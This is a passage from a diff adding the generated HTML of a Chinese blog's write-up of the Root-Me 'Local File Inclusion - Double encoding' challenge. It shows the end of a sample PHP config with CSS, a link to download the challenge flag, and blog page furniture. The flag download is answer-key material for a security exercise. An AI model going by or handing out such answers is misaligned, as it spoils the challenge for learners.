+      <span class="token string">"lastname"</span>      <span class="token operator">=</span><span class="token operator">></span> <span class="token string">"Smith"</span><span class="token punctuation">,</span>
+      <span class="token string">"phone"</span>         <span class="token operator">=</span><span class="token operator">></span> <span class="token string">"01 33 71 00 01"</span><span class="token punctuation">,</span>
+      <span class="token string">"mail"</span>          <span class="token operator">=</span><span class="token operator">></span> <span class="token string">"john.smith@thegame.com"</span>
+    <span class="token punctuation">]</span><span class="token punctuation">,</span>
+    <span class="token string">"global_style"</span>  <span class="token operator">=</span><span class="token operator">></span> '<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>style</span> <span class="token attr-name">media</span><span class="token attr-value"><span class="token punctuation">=</span><span class="token punctuation">"</span>screen<span class="token punctuation">"</span></span><span class="token punctuation">></span></span></span>
+      body<span class="token punctuation">{</span>
+        background<span class="token punctuation">:</span> <span class="token function">rgb</span><span class="token punctuation">(</span><span class="token number">231</span><span class="token punctuation">,</span> <span class="token number">231</span><span class="token punctuation">,</span> <span class="token number">231</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+        font<span class="token operator">-</span>family<span class="token punctuation">:</span> Tahoma<span class="token punctuation">,</span>Verdana<span class="token punctuation">,</span>Segoe<span class="token punctuation">,</span>sans<span class="token operator">-</span>serif<span class="token punctuation">;</span>
+        font<span class="token operator">-</span>size<span class="token punctuation">:</span> 14px<span class="token punctuation">;</span>
+      <span class="token punctuation">}</span>
+      div<span class="token shell-comment comment">#main{</span>
+        padding<span class="token punctuation">:</span> 20px 10px<span class="token punctuation">;</span>
+      <span class="token punctuation">}</span>
+      nav<span class="token punctuation">{</span>
+        border<span class="token punctuation">:</span> 1px solid <span class="token function">rgb</span><span class="token punctuation">(</span><span class="token number">101</span><span class="token punctuation">,</span> <span class="token number">101</span><span class="token punctuation">,</span> <span class="token number">101</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+        font<span class="token operator">-</span>size<span class="token punctuation">:</span> <span class="token number">0</span><span class="token punctuation">;</span>
+      <span class="token punctuation">}</span>
+      nav a<span class="token punctuation">{</span>
+        font<span class="token operator">-</span>size<span class="token punctuation">:</span> 14px<span class="token punctuation">;</span>
+        padding<span class="token punctuation">:</span> 5px 10px<span class="token punctuation">;</span>
+        box<span class="token operator">-</span>sizing<span class="token punctuation">:</span> border<span class="token operator">-</span>box<span class="token punctuation">;</span>
+        display<span class="token punctuation">:</span> inline<span class="token operator">-</span>block<span class="token punctuation">;</span>
+        text<span class="token operator">-</span>decoration<span class="token punctuation">:</span> none<span class="token punctuation">;</span>
+        color<span class="token punctuation">:</span> <span class="token shell-comment comment">#555;</span>
+      <span class="token punctuation">}</span>
+      nav a<span class="token punctuation">.</span>active<span class="token punctuation">{</span>
+        color<span class="token punctuation">:</span> <span class="token shell-comment comment">#fff;</span>
+        background<span class="token punctuation">:</span> <span class="token function">rgb</span><span class="token punctuation">(</span><span class="token number">119</span><span class="token punctuation">,</span> <span class="token number">138</span><span class="token punctuation">,</span> <span class="token number">144</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+      <span class="token punctuation">}</span>
+      nav a<span class="token punctuation">:</span>hover<span class="token punctuation">{</span>
+        color<span class="token punctuation">:</span> <span class="token shell-comment comment">#fff;</span>
+        background<span class="token punctuation">:</span> <span class="token function">rgb</span><span class="token punctuation">(</span><span class="token number">119</span><span class="token punctuation">,</span> <span class="token number">138</span><span class="token punctuation">,</span> <span class="token number">144</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+      <span class="token punctuation">}</span>
+      h2<span class="token punctuation">{</span>
+        margin<span class="token operator">-</span>top<span class="token punctuation">:</span><span class="token number">0</span><span class="token punctuation">;</span>
+      <span class="token punctuation">}</span>
+      <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>style</span><span class="token punctuation">></span></span></span>'
+  <span class="token punctuation">]</span><span class="token punctuation">;</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<hr>
+<h2 id="答案下载"><a href="#答案下载" class="headerlink" title="答案下载"></a>答案下载</h2><ul>
+<li>payload: <a href="#">无</a></li>
+<li>flag: <a href="./flagzip">下载</a></li>
+</ul>
+<blockquote>
+<p>flag 下载后的 flagzip 的文件需要手动更改后缀为 <code>*.zip</code>，然后解压即可（为了避免直接刷答案）</p>
+</blockquote>
+<script>
+        document.querySelectorAll('.github-emoji')
+          .forEach(el => {
+            if (!el.dataset.src) { return; }
+            const img = document.createElement('img');
+            img.style = 'display:none !important;';
+            img.src = el.dataset.src;
+            img.addEventListener('error', () => {
+              img.remove();
+              el.style.color = 'inherit';
+              el.style.backgroundImage = 'none';
+              el.style.background = 'none';
+            });
+            img.addEventListener('load', () => {
+              img.remove();
+            });
+            document.body.appendChild(img);
+          });
+      </script></div>
+    
+    <div id="article-extras">
+      
+
+  <section class="reprint" id="reprint-statement" aria-labelledby="reprint-title">
+    <h2 id="reprint-title">转载声明</h2>
+    <p>作者 <a href="/about/">EXP</a></p>
+    <p>原文 <a data-canonical href="https://exp-blog.com/safe/ctf/rootme/web-server/local-file-inclusion-double-encoding/">https://exp-blog.com/safe/ctf/rootme/web-server/local-file-inclusion-double-encoding/</a></p>
+    
+      <p>本文采用 <a target="_blank" href="https://creativecommons.org/licenses/by/4.0/deed.zh" rel="license noopener">CC BY 4.0</a>。</p>
+    
+  </section>
+
+
+      
+        
+        
+          <section class="reward" aria-labelledby="reward-title">
+            <h2 id="reward-title">你的赏识是我前进的动力</h2>
+            <div class="reward-tabs" role="tablist" aria-label="打赏方式">
+              
+                <button type="button" role="tab" id="reward-tab-alipay"
+                  aria-controls="reward-panel-alipay" aria-selected="true"
+                  tabindex="0" data-reward-method="alipay">支付宝</button>
+              
+                <button type="button" role="tab" id="reward-tab-wechat"
+                  aria-controls="reward-panel-wechat" aria-selected="false"
+                  tabindex="-1" data-reward-method="wechat">微信</button>
+              
+                <button type="button" role="tab" id="reward-tab-kofi"
+                  aria-controls="reward-panel-kofi" aria-selected="false"
+                  tabindex="-1" data-reward-method="kofi">Coffee</button>
+              
+            </div>
+            
+              <div role="tabpanel" id="reward-panel-alipay" aria-labelledby="reward-tab-alipay" >
+                <img src="/medias/reward/alipay.png" alt="支付宝打赏二维码" loading="lazy">
+                <p class="reward-label">支付宝</p>
+              </div>
+            
+              <div role="tabpanel" id="reward-panel-wechat" aria-labelledby="reward-tab-wechat" hidden>
+                <img src="/medias/reward/wechat.png" alt="微信打赏二维码" loading="lazy">
+                <p class="reward-label">微信</p>
+              </div>
+            
+              <div role="tabpanel" id="reward-panel-kofi" aria-labelledby="reward-tab-kofi" hidden>
+                <img src="/medias/reward/kofi.png" alt="Coffee打赏二维码" loading="lazy">
+                <p class="reward-label">Coffee</p>
+              </div>
+            
+          </section>
+        
+      
+      
+
+  <aside class="ad-card" aria-label="广告">
+    <span class="ad-label">广告</span>
+    <div class="ad-content">
+    
+      <ins class="adsbygoogle" style="display:block" data-ad-client="ca-pub-4642672915857408"
+        data-ad-slot="1280613842" data-ad-format="auto" data-full-width-responsive="true"></ins>
+      <script>(window.adsbygoogle = window.adsbygoogle || []).push({});</script>
+    
+    </div>
+  </aside>
+
+
+      
+        
+<section id="comments" data-repo="lyy289065406/exp-blog"
+  data-issue-term="/safe/ctf/rootme/web-server/local-file-inclusion-double-encoding/" >
+  <h2>评论</h2>
+  
+  <div class="comment-actions">
+    <a href="https://github.com/lyy289065406/exp-blog/issues/new?title=%2Fsafe%2Fctf%2Frootme%2Fweb-server%2Flocal-file-inclusion-double-encoding%2F&amp;body=%E3%80%90Root-Me%E3%80%91%20Local%20File%20Inclusion%20-%20Double%20encoding%0A%0Ahttps%3A%2F%2Fexp-blog.com%2Fsafe%2Fctf%2Frootme%2Fweb-server%2Flocal-file-inclusion-double-encoding%2F" target="_blank" rel="noopener">在 GitHub 发表评论</a>
+    <a href="https://github.com/lyy289065406/exp-blog/issues?q=%22%2Fsafe%2Fctf%2Frootme%2Fweb-server%2Flocal-file-inclusion-double-encoding%2F%22" target="_blank" rel="noopener">查看讨论归档</a>
+  </div>
+  <div id="comment-widget"></div>
+</section>
+
+      
+    </div>
+  </article>
+  
+    <aside class="toc" id="outline">
+      <h2>本文目录</h2>
+      <div id="outline-body"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E7%AD%94%E6%A1%88%E4%B8%8B%E8%BD%BD"><span class="toc-text">答案下载</span></a></li></ol></div>
+    </aside>
+  
+</div>
+</main>
+    </div>
+  </div>
+  <footer class="statusbar"><span>眈眈探求</span><span>UTF-8 · Markdown · <a target="_blank" rel="noopener" href="https://github.com/lyy289065406/exp-blog">GitHub</a></span></footer>
+  
+    <section id="wechat-card" popover="auto" aria-labelledby="wechat-card-title">
+      <div class="wechat-card-heading"><h2 id="wechat-card-title">关注微信公众号</h2><button id="wechat-close" type="button" aria-label="关闭微信二维码" popovertarget="wechat-card" popovertargetaction="hide">×</button></div>
+      <img src="/images/logo/exp-blog-wechat.jpg" alt="微信公众号二维码" loading="lazy">
+      <p>微信扫一扫，关注公众号</p>
+    </section>
+  
+  <dialog id="search" aria-labelledby="search-title" data-index="/workspace-search.json">
+    <form method="dialog"><h2 id="search-title">搜索文章</h2><button>关闭</button></form>
+    <input id="query" type="search" aria-label="搜索关键词" placeholder="文章标题、分类、标签">
+    <p id="search-status" role="status"></p>
+    <div id="results"></div>
+  </dialog>
+  <dialog id="image-preview" aria-label="大图预览">
+    <form method="dialog" class="image-preview-controls">
+      <a id="image-preview-original" target="_blank" rel="noopener">打开原图</a>
+      <button autofocus>关闭</button>
+    </form>
+    <img id="image-preview-content" alt="">
+  </dialog>
+  <script src="/workspace.js?v=02aedc4e75b3" defer></script>
+  
+</body>
+</html>
